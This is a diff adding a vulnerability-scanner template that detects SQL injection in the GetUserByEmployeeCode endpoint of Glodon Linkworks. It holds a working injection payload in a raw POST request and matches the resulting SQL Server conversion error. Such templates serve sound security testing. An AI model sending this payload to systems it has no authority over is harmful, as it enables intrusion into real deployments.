@@ -1,0 +1,30 @@
+id: glodon-linkworks-sqli
+info:
+  name: Glodon Linkworks GWGdWebService - SQL injection
+  severity: high
+  tags:
+  - glodon
+  - linkworks
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'POST /Org/service/Service.asmx/GetUserByEmployeeCode HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    employeeCode=1''-1/user--''&EncryptData=1
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code==500
+    - contains_any(header, "text/html", "text/plain")
+    - "contains_all(body, \"\u5728\u5C06 nvarchar \u503C\", \"\u8F6C\u6362\u6210\u6570\u636E\u7C7B\u578B int \u65F6\u5931\u8D25\
+      \")"
+    condition: and
